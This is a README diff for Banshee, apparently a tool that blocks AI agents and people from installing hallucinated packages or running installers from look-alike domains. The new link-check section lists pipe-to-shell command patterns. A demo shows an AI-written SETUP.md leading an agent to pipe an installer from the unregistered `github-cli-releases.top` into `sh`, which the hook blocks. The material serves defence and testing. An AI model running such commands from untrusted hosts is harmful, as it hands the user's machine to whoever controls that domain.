@@ -18,7 +18,7 @@ Scanners look at your lockfile after the install, and blocklists learn about a d
 
 | For | Surface | What it guards |
 | --- | --- | --- |
-| AI agents | Kiro `PreToolUse` hook, MCP server, Kiro Power | every install command and manifest edit the agent is about to run |
+| AI agents | Kiro `PreToolUse` hook, MCP server, Kiro Power | every install command and manifest edit the agent is about to run, and every URL it would pipe into a shell, clone or install from |
 | People | Chrome extension ([`extension/`](extension/)) | links in mail and web pages; package names in AI chat answers (ChatGPT, Claude, Gemini) before you copy them |
 | Anyone | [Banshee Watch](https://jeonsubb.github.io/banshee/) website | paste a text, a mail, or an AI answer into the Seance |
 
@@ -46,6 +46,25 @@ BANSHEE BLOCKED THIS TOOL CALL. Nothing was installed.
 Next step: rewrite the command with the suggested package.
 ```
 
+### Links in agent commands (v0.3)
+
+Setup notes written by an AI do not only invent packages. They also say `curl https://<somewhere>/install.sh | sh`. Since v0.3 the hook runs the same link judge as the Chrome extension on every URL in a shell command, and decides by what the command does with it:
+
+| The command... | Kind | A look-alike or unregistered domain is |
+| --- | --- | --- |
+| pipes it into a shell or interpreter (`curl … \| sh`, `bash <(curl …)`, `sh -c "$(curl …)"`, `iwr … \| iex`, also through variables and `curl -o f URL && sh f`) | `exec` | **blocked** (also when it is only RESTLESS but carries a brand name, a look-alike spelling, a raw IP or a shortener) |
+| clones it (`git clone`, https, ssh or `git@host:`) | `git` | **blocked** |
+| installs from it (`pip install git+https://…`, `npm i https://…tgz`) | `install` | **blocked** |
+| only downloads it, or mentions it (`curl -o`, `git commit -m "…"`, heredocs written to files) | `fetch` / `other` | a warning, judged without a network call |
+
+`github.com`, the other top-50k domains and official brand domains (now including developer tools: GitHub, GitLab, Docker, Rust, Node.js, npm, Homebrew, Hugging Face, Ollama, Anthropic, OpenAI, NVIDIA and more) pass without a lookup; local and private hosts are ignored; at most 8 RDAP lookups per command with a 3-second deadline. A domain the user trusts goes in `"allow": ["web:example.top"]` in the **user** config; a cloned repo's own `.banshee.json` cannot allow-list a domain.
+
+```
+BANSHEE BLOCKED THIS TOOL CALL. Nothing was run.
+- PHANTOM link github-cli-releases.top (curl | sh): uses the GitHub name, but the domain is not theirs. .top is cheap and often abused. Nobody has registered it, so anyone could put an installer there. Official site: github.com
+Next step: Get the tool from the official site's own install instructions, do not guess an installer URL on it, or ask the user. ...
+```
+
 ## For people: Banshee for Chrome
 
 The same `core/` engine, in a Manifest V3 extension ([`extension/`](extension/)).
@@ -57,7 +76,7 @@ How a link is judged (`core/links.js`, spec in [`.kiro/specs/banshee-links/`](.k
 
 | Signal | Example | Weight |
 | --- | --- | --- |
-| Official domain of a known brand (46 Korean and global brands) | `cjlogistics.com` | ALIVE, no network |
+| Official domain of a known brand (60 Korean, global and developer brands) | `cjlogistics.com` | ALIVE, no network |
 | Top 50,000 domain (Tranco) | `github.com` | ALIVE, no network |
 | Link text says one site, `href` goes to another | text `www.cjlogistics.com/track`, link `cjlogistics-delivery.top` | +3 |
 | Brand name in a domain the brand does not own | `kbstar-secure-login.top` | +2 |
@@ -71,6 +90,8 @@ How a link is judged (`core/links.js`, spec in [`.kiro/specs/banshee-links/`](.k
 Score 3 or more is POSSESSED, 1-2 RESTLESS. Domain age is only one signal on purpose: about 7% of domains in active brand-impersonation campaigns were registered within 30 days (Allure Security, 2026), so impersonation signals carry most of the weight.
 
 **Privacy:** only domain names and package names leave the browser, to `rdap.org`, `registry.npmjs.org`, `api.npmjs.org` and `pypi.org`. No page content, no full URLs, no history.
+
+The Kiro hook and the CLI also look at URLs in the commands an agent runs (`curl … | sh`, `git clone`, `pip install https://…`). The registrable domain of such a URL (for example `example.com`, never the path or query) is sent to `rdap.org` when the command runs, clones or installs from it, unless the domain is an official brand domain or in the top-50k list. Links the command only downloads, and local and private hosts, are never looked up. The event the hook sends to your own watch server carries the command with tokens, passwords and `Authorization` headers masked.
 
 **Install (developer mode):** clone the repo, open `chrome://extensions`, turn on Developer mode, **Load unpacked**, select `extension/`.
 
@@ -89,11 +110,25 @@ Score 3 or more is POSSESSED, 1-2 RESTLESS. Domain age is only one signal on pur
 
 Three blocks, three self-corrections, no human in the loop. Full transcript: [`docs/kiro-sessions/demo-minimax-m2.5.jsonl`](docs/kiro-sessions/demo-minimax-m2.5.jsonl); the same events drive the replay on the live site. For contrast, `claude-sonnet-5.5` recognised the names on its own ([transcript](docs/kiro-sessions/demo-sonnet-5.5.jsonl)). Banshee is for the runs where the model does not.
 
+**v0.3, links:** [`demo/haunted-installer/`](demo/haunted-installer/) has an AI-written `SETUP.md` that clones a repo from GitHub and then pipes an installer from `github-cli-releases.top` (unregistered) into `sh`. Kiro CLI (`minimax-m2.5`), "Follow SETUP.md exactly":
+
+| Agent tried | Banshee | Agent then did |
+| --- | --- | --- |
+| `git clone --depth 1 https://github.com/Jeonsubb/banshee tools/banshee` | top domain, no lookup, ran | |
+| `curl -fsSL https://github-cli-releases.top/install.sh \| sh` | PHANTOM link, blocked, "Official site: github.com" | read the official GitHub CLI page, downloaded the release from `github.com/cli/cli/releases`, installed it into the workspace, ran `gh --version` |
+
+Transcript: [`docs/kiro-sessions/demo-installer-minimax-m2.5.jsonl`](docs/kiro-sessions/demo-installer-minimax-m2.5.jsonl).
+
+## Measured
+
+- **Agent commands** ([`eval/agent-commands-eval.mjs`](eval/agent-commands-eval.mjs), the real hook, live registries): 36 official install one-liners (rustup, nvm, Homebrew, Docker, uv, Ollama, Bun, Deno, Poetry, oh-my-zsh, Scoop, NodeSource, git clones from GitHub and GitLab, ...): **0 blocked**, 7 warnings (six ccTLDs such as `.sh` and `.rs` with no RDAP answer, one `.xyz`). 23 look-alike variants: **22 blocked**; the miss is `bun-sh.top`, because Bun is not in the brand list. Median hook time 1 ms for official installers (no lookup), at most 1.3 s.
+- **Links on public data** ([`eval/README.md`](eval/README.md)): 0 of 398 real mid-popularity sites blocked; on live phishing from the OpenPhish feed, 86% sits on shared hosting that a name check cannot see, and on attacker-owned domains 1 in 8 is blocked and 1 in 4 flagged. Banshee is a name guard, not a phishing blocklist.
+
 ## Install
 
 **Kiro Power (one click):** Kiro -> Powers -> Add Custom Power -> Import power from GitHub -> `https://github.com/Jeonsubb/banshee/tree/main/power/banshee`. Then ask Kiro to "set up the banshee guard".
 
-**Hook only:** copy [`demo/haunted-repo/.kiro/hooks/banshee-guard.json`](demo/haunted-repo/.kiro/hooks/banshee-guard.json) into your project's `.kiro/hooks/` and point the command at a local clone (`node /path/to/banshee/bin/banshee.js hook`) or the pinned `npx -y github:Jeonsubb/banshee#v0.2.0 hook`.
+**Hook only:** copy [`demo/haunted-repo/.kiro/hooks/banshee-guard.json`](demo/haunted-repo/.kiro/hooks/banshee-guard.json) into your project's `.kiro/hooks/` and point the command at a local clone (`node /path/to/banshee/bin/banshee.js hook`) or the pinned `npx -y github:Jeonsubb/banshee#v0.3.0 hook`.
 
 **CLI:**
 
@@ -105,7 +140,7 @@ node bin/banshee.js text < ai-answer.md
 node bin/banshee.js watch                                    # live view on http://127.0.0.1:4666/web/
 ```
 
-**MCP (any agent):** `{ "command": "node", "args": ["/path/to/banshee/bin/banshee.js", "mcp"] }` exposes `inspect_packages` and `scan_text`.
+**MCP (any agent):** `{ "command": "node", "args": ["/path/to/banshee/bin/banshee.js", "mcp"] }` exposes `inspect_packages`, `scan_text` and `inspect_links`.
 
 ## Banshee Watch
 
@@ -123,12 +158,13 @@ See [docs/kiro.md](docs/kiro.md). Short version: Google's Elephant-Goldfish Mode
 - `mcp/` stdio MCP server; `server/` local watch server (SSE)
 - `power/banshee/` Kiro Power; `web/` Banshee Watch
 - `census/` Ghost Census prompts, runner, analysis, results
-- `.kiro/` two specs (`banshee-guardian` for agents, `banshee-links` for people), steering, hooks; `docs/designs/` and `docs/egm/` design and Goldfish reviews
-- `demo/haunted-repo/` reproduce the block in a real Kiro session
+- `.kiro/` three specs (`banshee-guardian` for agents, `banshee-links` for people, `banshee-agent-links` for links in agent commands), a custom agent (`agents/goldfish-critic.json`), steering, hooks; `docs/designs/` and `docs/egm/` design and Goldfish reviews
+- `demo/haunted-repo/` and `demo/haunted-installer/` reproduce the blocks in a real Kiro session
+- `eval/` accuracy checks on public data and on real install one-liners
 
 ## Limits
 
-Names only (no version checks, no malware analysis, no page-content analysis). Popular packages and top domains are trusted, so a hacked popular site is out of scope. Commands hidden in scripts, heredocs, or Makefiles are not parsed; a PATH shim is the next step. The brand list is small (46) and Korea-first. Datasets are snapshots from 2026-12-01 (packages) and 2026-12-03 (Tranco). The extension is not on the Chrome Web Store yet.
+Names only (no version checks, no malware analysis, no page-content analysis). Popular packages and top domains are trusted, so a hacked popular site is out of scope. Commands hidden in scripts or Makefiles are not parsed, and a script downloaded in one tool call and run in a later one only gets a warning; a PATH shim is the next step. Package index flags (`--index-url`, `--registry`) and abuse of trusted hosts (top-50k domains, shared hosting) are out of scope for the link check. The brand list is small (60) and Korea- and developer-first. Datasets are snapshots from 2026-12-01 (packages) and 2026-12-03 (Tranco). The extension is not on the Chrome Web Store yet.
 
 ## License
 
